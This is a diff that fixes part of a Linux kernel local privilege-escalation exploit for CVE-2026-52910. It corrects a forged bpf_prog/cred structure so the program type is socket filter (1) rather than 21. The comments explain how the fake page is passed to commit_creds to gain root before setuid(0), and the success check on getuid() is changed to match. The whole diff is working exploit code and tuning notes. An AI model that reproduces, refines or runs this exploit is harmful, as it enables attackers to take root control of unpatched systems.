@@ -1936,7 +1936,13 @@ static int target_gate(void)
  *
  *   +0x00 cred.usage / bpf_prog.pages+jited bits : 0x7ff7ffff
  *         (bit 19 clear => bpf_prog.cb_access == 0)
- *   +0x04 cred.uid == BPF_PROG_TYPE_SOCKET_FILTER (0x15) => type check
+ *   +0x04 cred.uid == bpf_prog.type == BPF_PROG_TYPE_SOCKET_FILTER (1).
+ *         Type 21 (BPF_PROG_TYPE_SK_REUSEPORT) must NOT be used: that branch
+ *         calls bpf_run_sk_reuseport(), where x20 is the packet hash, not
+ *         the prog, so the gadget would call commit_creds(hash).  With
+ *         type 1, reuseport_select_sock() takes run_bpf_filter() ->
+ *         bpf_prog_run_save_cb(), which sets x20 = prog and calls the
+ *         forged bpf_func with the fake page as the cred.
  *   +0x30 cred.cap_permitted == bpf_prog.bpf_func : target address
  *   +0x38 cred.cap_effective == bpf_prog.insnsi
  *   +0x40 cred.cap_bset
@@ -1955,7 +1961,7 @@ static int target_gate(void)
  * normal PREEMPT_DISABLE_OFFSET state (in_atomic_preempt_off() is false),
  * so scheduling keeps working while the task stays non-preemptible.
  *
- * After commit_creds(fake) the process runs with uid 21 (the prog type);
+ * After commit_creds(fake) the process runs with uid 1 (the prog type);
  * setuid(0) then installs a real cred copied from it, and the forged
  * page is kept pinned by the pipe fds across execve() so the bogus ->security
  * pointer is never freed.
@@ -2052,7 +2058,7 @@ static void kn_build_fake(unsigned long long target)
 {
     memset(kn_fake, 0, sizeof(kn_fake));
     *(uint32_t *)(kn_fake + 0x00) = 0x7ff7ffffu; /* usage; bit19 (cb_access) = 0 */
-    *(uint32_t *)(kn_fake + 0x04) = 0x15u;       /* uid == type == SOCKET_FILTER */
+    *(uint32_t *)(kn_fake + 0x04) = 1u;          /* uid == type == SOCKET_FILTER (1) */
     *(uint64_t *)(kn_fake + 0x28) = 0x1ffffffffffULL; /* cap_inheritable */
     *(uint64_t *)(kn_fake + 0x30) = target;           /* bpf_func */
     *(uint64_t *)(kn_fake + 0x38) = 0x1ffffffffffULL; /* cap_effective */
@@ -2506,7 +2512,7 @@ static int kn_main(int shell_mode, const char *cmd)
         /* Check before the second barrier: the worker never closes the
          * pipes once we stop participating, so the forged page stays
          * allocated for as long as the pipe fds remain open. */
-        if (getuid() == 21) {
+        if (getuid() == 1) {
             logf("[+] CVE-2026-52910 won after %lu rounds (timer=%ldns)\n",
                  iter, timer_ns);
             if (setuid(0))
